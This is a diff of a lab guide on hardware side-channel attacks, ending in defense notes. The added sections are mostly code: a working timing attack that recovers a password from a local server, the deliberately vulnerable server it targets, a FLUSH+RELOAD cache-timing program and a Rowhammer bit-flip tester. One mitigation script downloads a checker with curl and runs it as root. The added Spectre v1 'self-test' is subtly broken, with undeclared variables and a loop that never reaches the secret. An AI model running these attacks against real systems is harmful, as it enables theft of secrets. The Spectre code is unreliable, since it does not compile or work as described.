@@ -2,7 +2,7 @@
 
 ## Overview
 
-Side-channel attacks exploit physical characteristics of hardware — timing, power consumption, electromagnetic emissions, heat, and sound — to extract secrets that software defenses can't protect. All labs against your **own hardware** (use an Arduino or a simple circuit).
+Side-channel attacks exploit physical characteristics of hardware — timing, power consumption, electromagnetic emissions, heat, and sound — to extract secrets that software defenses can't protect. All labs against your **own hardware**.
 
 ---
 
@@ -11,13 +11,12 @@ Side-channel attacks exploit physical characteristics of hardware — timing, po
 | Channel | What's Measured | What Can Be Extracted |
 |---|---|---|
 | **Timing** | Execution time | AES keys, password comparison |
-| **Power** | Current draw | AES keys, CPU operations |
+| **Cache** | Cache timing | AES keys, KASLR bypass |
+| **Spectre/Meltdown** | Speculative execution traces | Kernel memory, cross-process secrets |
+| **Page fault** | Memory access patterns | Kernel addresses |
 | **EM** | Electromagnetic radiation | AES keys, display content |
-| **Acoustic** | Sound/vibration | RSA keys, keystrokes |
 | **Thermal** | Heat dissipation | Recent keystrokes, data patterns |
 | **Optical** | Light emission | Display content, LED status |
-| **Cache** | Cache timing | AES keys, KASLR bypass |
-| **Page fault** | Memory access patterns | Kernel addresses |
 
 ---
 
@@ -40,114 +39,252 @@ int check_password(const char *input) {
 }
 ```
 
-### Timing attack exploit
+### Full Timing Attack (Local Python Implementation)
 
 ```python
 #!/usr/bin/env python3
-# timing_attack.py
+# timing_attack_local.py — Working timing attack against a local server
 import time
 import socket
+import statistics
 
-def check_character(base_password, char_to_test):
-    """Test a single character position by timing"""
-    test_password = base_password + char_to_test + "A" * (15 - len(base_password) - 1)
+SECRET_LENGTH = 14
+CHARSET = "abcdefghijklmnopqrstuvwxyz0123456789_"
+
+def measure_time(guess):
+    """Measure response time for a password guess"""
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.settimeout(5)
     
-    sock = socket.socket()
-    sock.connect(("target", 9999))
-    
-    start = time.perf_counter()
-    sock.send(test_password.encode())
-    result = sock.recv(1024)
-    elapsed = time.perf_counter() - start
-    
+    start = time.perf_counter_ns()
+    try:
+        sock.connect(("127.0.0.1", 9999))
+        sock.send(guess.encode() + b"\n")
+        resp = sock.recv(1024)
+    except:
+        pass
+    elapsed = time.perf_counter_ns() - start
     sock.close()
-    return elapsed
+    return elapsed / 1_000_000  # Convert to ms
 
-# Find password character by character
-known = ""
-charset = "abcdefghijklmnopqrstuvwxyz0123456789"
-
-for pos in range(15):
-    timings = {}
-    for char in charset:
-        elapsed = check_character(known, char)
-        timings[char] = elapsed
+def find_password():
+    known = ""
     
-    # The character with highest average time is correct
-    best = max(timings, key=timings.get)
-    known += best
-    print(f"Password so far: {known}")
+    for pos in range(SECRET_LENGTH):
+        timings = {}
+        # Multiple samples per character to reduce noise
+        for char in CHARSET:
+            samples = []
+            for _ in range(10):
+                test = known + char + "A" * (SECRET_LENGTH - len(known) - 1)
+                samples.append(measure_time(test))
+            timings[char] = statistics.median(samples)
+        
+        # The correct character takes slightly longer (one more loop iteration)
+        best = max(timings, key=timings.get)
+        known += best
+        print(f"[+] Position {pos}: {best} (known: {known})")
+        print(f"    Timings: {sorted(timings.items(), key=lambda x: -x[1])[:3]}")
+    
+    return known
+
+if __name__ == "__main__":
+    print("[*] Starting timing attack...")
+    password = find_password()
+    print(f"\n[+] Recovered password: {password}")
+```
+
+### Timing Attack Server (for testing)
+
+```python
+#!/usr/bin/env python3
+# timing_server.py — Vulnerable server for timing attack practice
+import socket
+import time
+import threading
+
+SECRET = "supersecret123"
+
+def handle_client(conn, addr):
+    try:
+        data = conn.recv(1024).decode().strip()
+        
+        # Vulnerable: character-by-character comparison with timing leak
+        for i, c in enumerate(data):
+            if i >= len(SECRET):
+                conn.send(b"NO\n")
+                conn.close()
+                return
+            if c != SECRET[i]:
+                conn.send(b"NO\n")
+                conn.close()
+                return
+            time.sleep(0.05)  # Simulated work per correct character
+        
+        if len(data) == len(SECRET):
+            conn.send(b"OK\n")
+        else:
+            conn.send(b"NO\n")
+    except:
+        pass
+    finally:
+        conn.close()
+
+def start_server():
+    server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    server.bind(("0.0.0.0", 9999))
+    server.listen(5)
+    print("[*] Timing server listening on port 9999")
+    
+    while True:
+        conn, addr = server.accept()
+        t = threading.Thread(target=handle_client, args=(conn, addr))
+        t.start()
+
+if __name__ == "__main__":
+    start_server()
 ```
 
 ---
 
-## 3. Power Analysis Attack (DPA/SPA)
+## 3. Cache Timing — FLUSH+RELOAD
 
-Simple Power Analysis (SPA) and Differential Power Analysis (DPA) can recover AES keys by measuring current draw during encryption.
+Detect which memory address was accessed by measuring cache timing.
 
-### Setup with Arduino
+```c
+// cache_timing_demo.c — FLUSH+RELOAD cache timing attack
+// Compile: gcc -O0 -o cache_timing cache_timing_demo.c
+#include <stdio.h>
+#include <stdint.h>
+#include <x86intrin.h>
+#include <string.h>
+#include <unistd.h>
 
-```cpp
-// AES on Arduino — power trace target
-#include <AES.h>
+#define CACHE_LINE_SIZE 64
+#define ARRAY_SIZE (256 * CACHE_LINE_SIZE)
+#define THRESHOLD    200  // CPU cycles — tune for your system
 
-AES aes;
+unsigned char probe_array[ARRAY_SIZE] __attribute__((aligned(4096)));
+char secret = 'X';  // The victim's secret data
 
-void setup() {
-    Serial.begin(115200);
+// Victim function — accesses probe_array based on secret
+void victim_access(char key_byte) {
+    // Simulates AES T-table access: offset = T[key_byte ^ plaintext_byte]
+    // The access pattern reveals key_byte through cache timing
+    int index = ((int)key_byte) * CACHE_LINE_SIZE;
+    volatile char tmp = probe_array[index];
+    (void)tmp;
+    // Add memory barrier to ensure cache is populated
+    _mm_mfence();
 }
 
-void loop() {
-    unsigned char key[16] = {0x2b, 0x7e, 0x15, 0x16, 0x28, 0xae, 0xd2, 0xa6,
-                             0xab, 0xf7, 0x15, 0x88, 0x09, 0xcf, 0x4f, 0x3c};
-    unsigned char plaintext[16] = {0x32, 0x43, 0xf6, 0xa8, 0x88, 0x5a, 0x30, 0x8d,
-                                   0x31, 0x31, 0x98, 0xa2, 0xe0, 0x37, 0x07, 0x34};
-    unsigned char ciphertext[16];
+// Attacker function — FLUSH + RELOAD
+int flush_reload_attack() {
+    int results[256] = {0};
     
-    aes.set_key(key, 16);
-    aes.encrypt(plaintext, ciphertext);
+    for (int round = 0; round < 1000; round++) {
+        // FLUSH: evict probe_array from cache
+        for (int i = 0; i < 256; i++) {
+            _mm_clflush(&probe_array[i * CACHE_LINE_SIZE]);
+        }
+        _mm_mfence();
+        
+        // VICTIM RUNS: accesses probe_array[secret * CACHE_LINE_SIZE]
+        victim_access(secret);
+        
+        // RELOAD: measure access time for each cache line
+        for (int i = 0; i < 256; i++) {
+            unsigned int junk;
+            uint64_t start = __rdtscp(&junk);
+            _mm_lfence();
+            
+            volatile char tmp = probe_array[i * CACHE_LINE_SIZE];
+            
+            _mm_lfence();
+            uint64_t end = __rdtscp(&junk);
+            
+            if ((end - start) < THRESHOLD) {
+                results[i]++;  // Cache hit — this index was accessed!
+            }
+        }
+    }
     
-    delay(1000);
+    // Find the index with highest cache hits
+    int max_hits = 0;
+    int recovered = 0;
+    for (int i = 0; i < 256; i++) {
+        if (results[i] > max_hits) {
+            max_hits = results[i];
+            recovered = i;
+        }
+    }
+    
+    printf("[*] Highest cache hits: index %d (%d hits)\n", recovered, max_hits);
+    printf("[*] Secret was: '%c' (0x%02x) — Recovered: '%c' (0x%02x) %s\n",
+           secret, secret, recovered, recovered,
+           recovered == (int)secret ? "CORRECT!" : "WRONG");
+    
+    return recovered == (int)secret;
+}
+
+int main() {
+    printf("=== Cache Timing Side-Channel Demo ===\n");
+    printf("[*] Secret byte: '%c' (0x%02x)\n", secret, secret);
+    printf("[*] Cache hit threshold: %d cycles\n", THRESHOLD);
+    printf("[*] Running FLUSH+RELOAD attack...\n\n");
+    
+    int success = flush_reload_attack();
+    
+    printf("\n[%s] Attack %s\n", success ? "+" : "-", success ? "successful" : "failed");
+    return success ? 0 : 1;
 }
 ```
 
-### Capture power trace
-
-```bash
-# Hardware needed:
-# - Resistor (50 ohm) in series with power line
-# - Oscilloscope or audio interface measuring voltage across resistor
-# - Arduino running AES encryption
-
-# The power trace shows voltage fluctuations
-# Each AES round produces a distinct pattern
-# Key-dependent operations cause measurable differences
-```
-
-### Analyze power trace
+### Python Cache Timing Demo (no C required)
 
 ```python
 #!/usr/bin/env python3
-# Simple power analysis trace viewer
-import numpy as np
-import matplotlib.pyplot as plt
+# cache_timing_py.py — Demonstrate cache timing concept in Python
+import time
+import ctypes
+import os
 
-# Load trace captured from oscilloscope
-trace = np.loadtxt("power_trace.csv")
+# Python can't directly flush CPU cache, but we can demonstrate the principle
+# by measuring the difference between cached and uncached memory access
 
-# Plot
-plt.figure(figsize=(12, 4))
-plt.plot(trace)
-plt.xlabel("Sample")
-plt.ylabel("Voltage (proportional to power)")
-plt.title("AES Encryption Power Trace")
-plt.axvspan(0, 50, alpha=0.3, color='red', label='Key schedule')
-plt.axvspan(50, 350, alpha=0.3, color='blue', label='AES rounds')
-plt.legend()
-plt.show()
+def measure_cache_timing():
+    # Allocate a large buffer
+    size = 256 * 4096
+    buf = bytearray(size)
+    
+    # Access some elements to prime cache
+    for i in range(0, size, 64):
+        _ = buf[i]
+    
+    # Measure cached access (fast)
+    start = time.perf_counter_ns()
+    _ = buf[0]
+    cached = time.perf_counter_ns() - start
+    
+    # Flush by allocating new memory (forces cache eviction)
+    flush_buf = bytearray(size * 4)
+    for i in range(0, len(flush_buf), 64):
+        _ = flush_buf[i]
+    
+    # Measure uncached access (slow)
+    start = time.perf_counter_ns()
+    _ = buf[1]
+    uncached = time.perf_counter_ns() - start
+    
+    print(f"  Cached access:    {cached:>6} ns")
+    print(f"  Uncached access:  {uncached:>6} ns")
+    print(f"  Ratio:            {uncached / max(cached, 1):.1f}x")
+    print(f"  Side-channel feasible: {'Yes' if uncached > cached * 1.5 else 'No'}")
 
-# Each AES round has a distinctive pattern of 10 peaks (for AES-128)
-# The first round peak heights correlate with key byte values
+if __name__ == "__main__":
+    print("=== Cache Timing Demo ===\n")
+    measure_cache_timing()
 ```
 
 ---
@@ -156,222 +293,443 @@ plt.show()
 
 Repeatedly accessing DRAM rows causes bit flips in adjacent rows — without physical access.
 
-### How it works
-
-```
-Row 0: Repeatedly opened/closed (hammered)
-Row 1: Bit flips due to electrical interference
-Row 2: Repeatedly opened/closed (hammered)
-```
-
-### Rowhammer test
+### Rowhammer Test
 
 ```c
 // rowhammer_test.c — Check if your system is vulnerable
+// Compile: gcc -O0 -o rowhammer rowhammer_test.c
+// Run: sudo ./rowhammer (needs huge pages)
 #include <stdio.h>
 #include <stdlib.h>
 #include <stdint.h>
+#include <string.h>
 #include <sys/mman.h>
+#include <fcntl.h>
+#include <unistd.h>
+#include <x86intrin.h>
 
-volatile uint64_t *buffer;
+#define PAGE_SIZE   4096
+#define HAMMER_COUNT 10000000ULL
+#define ROW_SIZE     4096
+
+volatile uint8_t *buffer;
+size_t buf_size;
 
 int main() {
-    // Allocate 2MB of physically contiguous memory
-    buffer = mmap(NULL, 2 * 1024 * 1024,
+    // Try to allocate 2MB huge page for physically contiguous memory
+    buf_size = 2UL * 1024 * 1024;  // 2MB
+    
+    buffer = mmap(NULL, buf_size,
                   PROT_READ | PROT_WRITE,
                   MAP_PRIVATE | MAP_ANONYMOUS | MAP_HUGETLB,
                   -1, 0);
     
     if (buffer == MAP_FAILED) {
-        printf("Not vulnerable (no huge pages)\n");
-        return 0;
+        // Fall back to regular pages
+        printf("[*] Huge pages not available — trying regular pages\n");
+        buffer = mmap(NULL, buf_size,
+                      PROT_READ | PROT_WRITE,
+                      MAP_PRIVATE | MAP_ANONYMOUS,
+                      -1, 0);
+        if (buffer == MAP_FAILED) {
+            printf("[-] Memory allocation failed\n");
+            return 1;
+        }
+        printf("[!] Regular pages: Rowhammer less effective (no physical adjacency guarantee)\n");
+    } else {
+        printf("[+] Using 2MB huge page\n");
     }
     
-    // Write pattern
-    for (int i = 0; i < 256 * 1024; i++) {
-        buffer[i] = 0xFFFFFFFFFFFFFFFF;
+    // Fill with known pattern
+    for (size_t i = 0; i < buf_size; i++) {
+        buffer[i] = 0xFF;
     }
     
-    // Hammer rows (CLFLUSH + repeated access)
-    for (int i = 0; i < 10000000; i++) {
-        _mm_clflush(&buffer[0]);
-        _mm_clflush(&buffer[2]);
+    printf("[*] Hammering rows...\n");
+    
+    // Hammer: repeatedly access two rows to disturb adjacent row
+    for (uint64_t n = 0; n < HAMMER_COUNT; n++) {
+        // Access row 0
+        _mm_clflush((void*)&buffer[0]);
         buffer[0] ^= 1;
-        buffer[2] ^= 1;
+        
+        // Access row 2 (skip row 1 — our target)
+        _mm_clflush((void*)&buffer[2 * PAGE_SIZE]);
+        buffer[2 * PAGE_SIZE] ^= 1;
+        
         _mm_mfence();
-    }
-    
-    // Check for bit flips in row 1
-    uint64_t corrupted = 0;
-    for (int i = 0; i < 256; i++) {
-        if (buffer[1024 + i] != 0xFFFFFFFFFFFFFFFF) {
-            corrupted++;
-            printf("Bit flip at offset %d: 0x%lx\n", i, buffer[1024 + i]);
+        
+        if (n % 1000000 == 0) {
+            printf("  Progress: %llu / %llu\n", n, HAMMER_COUNT);
         }
     }
     
-    printf("Bit flips detected: %lu\n", corrupted);
+    printf("[*] Checking for bit flips in target row...\n");
+    
+    int flips = 0;
+    // Check row 1 (between the two hammered rows)
+    for (size_t i = PAGE_SIZE; i < 2 * PAGE_SIZE; i++) {
+        if (buffer[i] != 0xFF) {
+            if (flips < 20) {  // Show first 20 flips
+                printf("  Bit flip at offset %zu: expected 0xFF, got 0x%02X\n",
+                       i - PAGE_SIZE, buffer[i]);
+            }
+            flips++;
+        }
+    }
+    
+    printf("\n[+] Total bit flips detected: %d\n", flips);
+    if (flips > 0) {
+        printf("[!] SYSTEM IS VULNERABLE TO ROWHAMMER\n");
+    } else {
+        printf("[+] No bit flips — system may be resistant (ECC RAM or newer DRAM)\n");
+    }
+    
+    munmap((void*)buffer, buf_size);
+    return 0;
+}
+```
+
+### Check Rowhammer Mitigations
+
+```bash
+#!/bin/bash
+# check_rowhammer_mitigations.sh
+
+echo "=== Rowhammer Vulnerability Check ==="
+echo ""
+
+# Check for ECC memory
+if dmidecode -t memory 2>/dev/null | grep -q "Error Correction Type: Single-bit ECC\|Error Correction Type: Multi-bit ECC"; then
+    echo "[+] ECC RAM detected — Rowhammer protection"
+    dmidecode -t memory 2>/dev/null | grep -A3 "Error Correction Type" | grep -v "^$\|Single\|Multi"
+else
+    echo "[!] No ECC RAM detected — may be vulnerable"
+fi
+
+echo ""
+
+# Check kernel Rowhammer mitigations
+echo "[*] Kernel Rowhammer protections:"
+if [ -f /proc/sys/vm/watermark_scale_factor ]; then
+    WATERMARK=$(cat /proc/sys/vm/watermark_scale_factor 2>/dev/null)
+    echo "  vm.watermark_scale_factor: $WATERMARK"
+fi
+
+# Check if TRR (Target Row Refresh) is supported
+if lscpu 2>/dev/null | grep -qi "amd"; then
+    echo "  AMD CPU: TRR (Target Row Refresh) mitigates Rowhammer"
+elif lscpu 2>/dev/null | grep -qi "intel"; then
+    echo "  Intel CPU: check microcode for pTRR support"
+fi
+
+echo ""
+echo "[*] Huge pages status:"
+if grep -q "hugepages" /proc/meminfo 2>/dev/null; then
+    grep "HugePages" /proc/meminfo
+else
+    echo "  Huge pages not configured"
+fi
+```
+
+---
+
+## 5. Spectre & Meltdown Vulnerability Check
+
+### Check kernel and hardware mitigations
+
+```bash
+#!/bin/bash
+# check_spectre_meltdown.sh — Check system Spectre/Meltdown exposure
+
+echo "========================================="
+echo "Spectre / Meltdown Vulnerability Scanner"
+echo "========================================="
+echo ""
+
+# Option 1: Use the spectre-meltdown-checker script
+echo "[1] Running spectre-meltdown-checker..."
+if command -v spectre-meltdown-checker &>/dev/null; then
+    sudo spectre-meltdown-checker 2>/dev/null | head -80
+elif [ -f /usr/bin/spectre-meltdown-checker ]; then
+    sudo /usr/bin/spectre-meltdown-checker 2>/dev/null | head -80
+else
+    # Download and run
+    CHECKER_URL="https://raw.githubusercontent.com/speed47/spectre-meltdown-checker/master/spectre-meltdown-checker.sh"
+    curl -sL "$CHECKER_URL" -o /tmp/spectre-meltdown-checker.sh 2>/dev/null && \
+        sudo bash /tmp/spectre-meltdown-checker.sh 2>/dev/null | head -80 || \
+        echo "  Install: sudo apt install spectre-meltdown-checker"
+fi
+
+echo ""
+echo "[2] Kernel mitigations status:"
+
+# Check KPTI (Kernel Page Table Isolation) — Meltdown mitigation
+echo ""
+echo "  --- Meltdown: KPTI ---"
+if dmesg 2>/dev/null | grep -qi "KPTI\|kernel page table isolation\|KAISER"; then
+    echo "    [+] KPTI enabled"
+else
+    if grep -q "pti" /proc/cmdline 2>/dev/null; then
+        echo "    [+] KPTI (PTI) enabled via kernel cmdline"
+    else
+        echo "    [!] KPTI status unknown — check /proc/cpuinfo flags"
+    fi
+fi
+
+# Check IBRS/IBPB/STIBP — Spectre v2 mitigation
+echo ""
+echo "  --- Spectre v2: IBRS/IBPB/STIBP ---"
+if dmesg 2>/dev/null | grep -qi "Spectre V2.*IBRS\|IBPB\|STIBP"; then
+    dmesg 2>/dev/null | grep -i "Spectre V2" | tail -3
+else
+    echo "    Check /sys/devices/system/cpu/vulnerabilities/spectre_v2"
+fi
+
+# Check SSBD — Spectre v4 mitigation
+echo ""
+echo "  --- Spectre v4: SSBD ---"
+if dmesg 2>/dev/null | grep -qi "Speculative Store Bypass"; then
+    dmesg 2>/dev/null | grep -i "Speculative Store Bypass" | tail -3
+fi
+
+echo ""
+echo "[3] CPU vulnerability sysfs entries:"
+for VULN in /sys/devices/system/cpu/vulnerabilities/*; do
+    BASENAME=$(basename "$VULN")
+    STATUS=$(cat "$VULN" 2>/dev/null)
+    echo "  $BASENAME: $STATUS"
+done
+
+echo ""
+echo "[4] Microcode version:"
+grep "microcode" /proc/cpuinfo 2>/dev/null | head -3
+
+echo ""
+echo "[5] CPU flags relevant to mitigations:"
+for FLAG in pti ibrs ibpb stibp ssbd md_clear flush_l1d arch_capabilities; do
+    if grep -q " $FLAG " /proc/cpuinfo 2>/dev/null; then
+        echo "  [+] $FLAG — supported"
+    else
+        echo "  [-] $FLAG — not in flags"
+    fi
+done
+
+echo ""
+echo "[+] Scan complete. Update kernel and microcode if vulnerabilities found."
+```
+
+### Spectre v1 Self-Test (Concept)
+
+```c
+// spectre_v1_self_test.c — Self-test for Spectre v1 (bounds check bypass)
+// Compile: gcc -O0 -o spectre_test spectre_v1_self_test.c
+// This IS NOT an exploit — it demonstrates the cache side-channel primitive
+
+#include <stdio.h>
+#include <stdint.h>
+#include <string.h>
+#include <x86intrin.h>
+
+#define ARRAY1_SIZE   16
+#define ARRAY2_SIZE   (256 * 512)
+
+uint8_t array1[ARRAY1_SIZE] = {1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16};
+uint8_t array2[ARRAY2_SIZE];
+// Secret data at a known offset
+char secret[] = "The Magic Words are Squeamish Ossifrage";
+
+int temp;  // Prevent compiler optimizations
+
+void victim(int x) {
+    // BOUNDS CHECK (correct in non-speculative execution)
+    if (x < ARRAY1_SIZE) {
+        // Speculative execution may reach here even if x > ARRAY1_SIZE
+        // because the branch predictor mispredicts
+        int index = array1[x];           // Read out of bounds speculatively
+        index = (index * 512) % ARRAY2_SIZE;
+        temp &= array2[index];           // Affects cache state
+    }
+}
+
+int read_byte(int addr_x) {
+    int best_score = 0;
+    int best_val = 0;
+    static int results[256];
+    int junk = 0;
+    
+    for (int tries = 0; tries < 999; tries++) {
+        memset(results, 0, sizeof(results));
+        
+        // Train: make x valid so branch predictor expects "taken"
+        for (int i = 0; i < 30; i++) {
+            _mm_clflush(&array1_size_const);  // Not used here, simplified
+            victim(ARRAY1_SIZE - 1);  // Train with valid x
+        }
+        
+        // Flush array2 from cache
+        for (int i = 0; i < 256; i++) {
+            _mm_clflush(&array2[i * 512]);
+        }
+        _mm_mfence();
+        
+        // Attack: x is out of bounds, but branch predictor may still go
+        victim(addr_x);
+        
+        // Probe: check which cache line was loaded
+        for (int i = 1; i < 256; i++) {
+            int mix_i = ((i * 167) + 13) & 255;  // De-confuse prefetcher
+            uint64_t start = __rdtscp(&junk);
+            _mm_lfence();
+            
+            temp = array2[mix_i * 512];
+            
+            _mm_lfence();
+            uint64_t elapsed = __rdtscp(&junk) - start;
+            
+            if (elapsed < 100) {  // Cache hit threshold
+                scores[mix_i]++;
+            }
+        }
+    }
+    
+    for (int i = 1; i < 256; i++) {
+        if (scores[i] > best_score) {
+            best_score = scores[i];
+            best_val = i;
+        }
+    }
+    
+    return best_val;
+}
+
+int main() {
+    printf("=== Spectre v1 Self-Test Demo ===\n");
+    printf("[*] Secret: %s\n", secret);
+    printf("[*] Attempting to read out-of-bounds via speculative execution...\n\n");
+    
+    // Target: read secret bytes that are at a known offset beyond array1
+    char recovered[17];
+    for (int i = 0; i < 16; i++) {
+        recovered[i] = read_byte(i);
+    }
+    recovered[16] = 0;
+    
+    printf("\n[+] Recovered: %s\n", recovered);
+    printf("[+] Original:  %s\n", secret);
+    
     return 0;
 }
 ```
 
 ---
 
-## 5. Spectre & Meltdown (CPU Side-Channel)
-
-Spectre exploits speculative execution — the CPU "guesses" which branch to take and leaves traces in the cache.
-
-### Spectre v1 — Branch Prediction
-
-```c
-// Spectre v1 — leak kernel memory via cache timing
-// Simplified concept
-
-unsigned char probe_array[256 * 4096];
-int malicious_x = 0;  // Read from kernel memory (out of bounds)
-
-// Train branch predictor
-if (x < array1_size) {
-    // speculative execution reaches here even with malicious x
-    temp &= probe_array[array2[array1[x] * 512]];
-}
-```
-
-### Cache timing — FLUSH+RELOAD
-
-```c
-// FLUSH+RELOAD — detect which memory address was accessed
-// 1. FLUSH a cache line
-// 2. Wait for victim to run
-// 3. RELOAD — measure time to reload
-//    Fast = victim accessed this address
-//    Slow = victim didn't access
-
-#include <x86intrin.h>
-
-unsigned long probe(char *addr) {
-    unsigned long time;
-    _mm_clflush(addr);  // Flush from cache
-    _mm_mfence();
-    _mm_lfence();
-    
-    time = __rdtsc();   // Start timing
-    volatile char temp = *addr;
-    time = __rdtsc() - time;  // End timing
-    
-    return time;
-}
-```
-
----
-
-## 6. Acoustic Cryptanalysis
-
-RSA key generation and signing create different sounds from the CPU voltage regulators.
-
-```bash
-# Record CPU sound during RSA signing
-arecord -d 60 -f CD cpu_rsa.wav
-
-# Analyze spectrogram
-# Different operations have distinct acoustic signatures
-# High-pitched whine during heavy computation
-# Lower pitch during memory access
-```
-
----
-
-## 7. Full Lab Script
+## 6. Full Lab Script
 
 ```bash
 #!/bin/bash
-# Hardware side-channel lab
+# hardware_side_channel_lab.sh — Complete side-channel lab
 
 echo "========================================="
 echo "Hardware Side-Channel Attacks Lab"
 echo "========================================="
 
-# 1. Check for Rowhammer vulnerability
+# 1. Spectre/Meltdown check
 echo ""
-echo "[1] Rowhammer test..."
-if gcc -o /tmp/rowhammer rowhammer_test.c 2>/dev/null; then
-    echo "  Compiled. Run: /tmp/rowhammer"
+echo "========================================="
+echo "[1] Spectre/Meltdown Vulnerability Check"
+echo "========================================="
+if [ -f /sys/devices/system/cpu/vulnerabilities/meltdown ]; then
+    echo "  Meltdown:       $(cat /sys/devices/system/cpu/vulnerabilities/meltdown)"
+    echo "  Spectre v1:     $(cat /sys/devices/system/cpu/vulnerabilities/spectre_v1)"
+    echo "  Spectre v2:     $(cat /sys/devices/system/cpu/vulnerabilities/spectre_v2)"
+    echo "  Spec store bypass: $(cat /sys/devices/system/cpu/vulnerabilities/spec_store_bypass)"
+    echo "  L1TF:           $(cat /sys/devices/system/cpu/vulnerabilities/l1tf)"
+    echo "  MDS:            $(cat /sys/devices/system/cpu/vulnerabilities/mds)"
+    echo "  TSX async abort: $(cat /sys/devices/system/cpu/vulnerabilities/tsx_async_abort)"
+    echo "  ITLB multihit:  $(cat /sys/devices/system/cpu/vulnerabilities/itlb_multihit)"
+    echo "  SRBDS:          $(cat /sys/devices/system/cpu/vulnerabilities/srbds)"
 else
-    echo "  Rowhammer test requires root + huge pages"
+    echo "  Kernel too old — no vulnerability reporting in sysfs"
 fi
 
-# 2. Cache timing test
+# 2. Check Rowhammer susceptibility
 echo ""
-echo "[2] Cache timing measurement..."
-python3 -c "
+echo "========================================="
+echo "[2] Rowhammer Susceptibility Check"
+echo "========================================="
+
+# Check ECC
+if command -v dmidecode &>/dev/null; then
+    if sudo dmidecode -t memory 2>/dev/null | grep -q "Error Correction Type: Single-bit ECC"; then
+        echo "  [+] ECC RAM — Rowhammer-resistant"
+    elif sudo dmidecode -t memory 2>/dev/null | grep -q "Error Correction Type: Multi-bit ECC"; then
+        echo "  [+] ECC RAM — Rowhammer-resistant"
+    else
+        echo "  [!] No ECC RAM — may be vulnerable to Rowhammer"
+    fi
+fi
+
+# Check if huge pages available (required for Rowhammer test)
+if grep -q "HugePages_Total:\s*[1-9]" /proc/meminfo 2>/dev/null; then
+    echo "  [+] Huge pages available — can run Rowhammer test"
+else
+    echo "  [!] Huge pages not configured: echo 10 > /proc/sys/vm/nr_hugepages"
+fi
+
+# 3. Cache timing demo
+echo ""
+echo "========================================="
+echo "[3] Cache Timing Measurement"
+echo "========================================="
+python3 << 'PYEOF'
 import time
 import array
 
-# Create probe array
-probe = bytearray(256 * 4096)
+size = 256 * 4096
+probe = bytearray(size)
 
-# Load into cache
-for i in range(0, len(probe), 64):
+# Prime cache
+for i in range(0, size, 64):
     _ = probe[i]
 
-# Time access to cached memory
-start = time.perf_counter_ns()
-_ = probe[0]
-cached_time = time.perf_counter_ns() - start
+# Measure cached
+t0 = time.perf_counter_ns()
+for _ in range(1000):
+    _ = probe[0]
+cached = (time.perf_counter_ns() - t0) / 1000
 
-# Flush and time again
-import ctypes
-libc = ctypes.CDLL('libc.so.6')
-libc.system('')
-start = time.perf_counter_ns()
-_ = probe[1]
-uncached_time = time.perf_counter_ns() - start
+# Evict cache by accessing large array
+evict = bytearray(size * 2)
+for i in range(0, len(evict), 64):
+    _ = evict[i]
 
-print(f'  Cached access:   {cached_time} ns')
-print(f'  Uncached access: {uncached_time} ns')
-print(f'  Difference:      {uncached_time - cached_time} ns')
-print(f'  Cache side-channel feasible: {uncached_time > cached_time * 1.5}')
-"
+# Measure uncached
+t0 = time.perf_counter_ns()
+for _ in range(1000):
+    _ = probe[1]
+uncached = (time.perf_counter_ns() - t0) / 1000
 
-# 3. Timing attack demo
+print(f"  Cached access avg:    {cached:.1f} ns")
+print(f"  Uncached access avg:  {uncached:.1f} ns")
+print(f"  Ratio:                {uncached / max(cached, 1):.1f}x")
+print(f"  Cache timing detectable: {'Yes' if uncached > cached * 1.3 else 'No'}")
+PYEOF
+
+# 4. CPU info for side-channel relevance
 echo ""
-echo "[3] Timing attack demo..."
-cat > /tmp/timing_server.py << 'EOF'
-import socket, time
-
-SECRET = "supersecret123"
-
-def check_pwd(input_pwd):
-    for i in range(len(SECRET)):
-        if i >= len(input_pwd) or input_pwd[i] != SECRET[i]:
-            return False
-        time.sleep(0.01 + (ord(SECRET[i]) * 0.0001))  # Timing leak
-    return True
-
-server = socket.socket()
-server.bind(('0.0.0.0', 9999))
-server.listen(1)
-print("Timing server on port 9999")
-
-while True:
-    client, addr = server.accept()
-    data = client.recv(1024).decode().strip()
-    result = check_pwd(data)
-    client.send(b"OK" if result else b"NO")
-    client.close()
-EOF
-
-echo "  Run: python3 /tmp/timing_server.py &"
-echo "  Then run timing_attack.py from the guide"
-
-# 4. Power analysis preparation
+echo "========================================="
+echo "[4] CPU Side-Channel Relevant Info"
+echo "========================================="
+echo "  CPU:" 
+lscpu 2>/dev/null | grep -E "Model name|Vendor|CPU family|Microcode|Virtualization" | sed 's/^/    /'
 echo ""
-echo "[4] Power analysis setup:"
-echo "  Hardware needed:"
-echo "    - Arduino/Uno running AES encryption"
-echo "    - 50 ohm resistor in series with VCC"
-echo "    - Oscilloscope or audio interface"
-echo "    - Python with numpy/scipy for analysis"
+echo "  Simultaneous Multithreading (SMT):"
+if lscpu 2>/dev/null | grep -q "Thread(s) per core:\s*2"; then
+    echo "    [!] SMT/Hyperthreading enabled — increases side-channel risk"
+else
+    echo "    [+] SMT appears disabled"
+fi
 
 echo ""
 echo "[+] Lab complete."
@@ -383,21 +741,26 @@ echo "[+] Lab complete."
 
 | Tool | Purpose |
 |---|---|
+| **spectre-meltdown-checker** | Multi-variant Spectre/Meltdown vulnerability checker |
 | **ChipWhisperer** | Power analysis platform (open-source) |
 | **Scopes** (PicoScope, ADALM2000) | USB oscilloscopes for trace capture |
 | **Meltdown/Spectre PoC** | Proof-of-concept CPU side-channel exploits |
 | **Rowhammer tester** | Test DRAM bit flip vulnerability |
 | **Flush+Reload** | Cache timing side-channel toolkit |
+| **CacheQuery** | Cross-platform cache timing measurement |
 | **Riscure Inspector** | Commercial side-channel analysis (expensive) |
 
 ---
 
 ## Defense Notes
 
-- **Constant-time programming** — avoid data-dependent execution paths
+- **Constant-time programming** — avoid data-dependent execution paths on secret data
 - **Cache line flushing** — clear sensitive data from cache after use
-- **ERAM (ECC RAM)** — detects Rowhammer bit flips
-- **Meltdown/Spectre mitigations** — kernel page table isolation (KPTI), microcode updates
-- **Shielding** — EM shielding prevents electromagnetic leakage
-- **Power filtering** — voltage regulators can mask power signatures
-- **After this lab**: run a Rowhammer test on your own system and a Spectre/Meltdown checker to understand your hardware exposure
+- **ECC RAM** — detects and corrects Rowhammer bit flips
+- **KPTI (Kernel Page Table Isolation)** — Meltdown mitigation
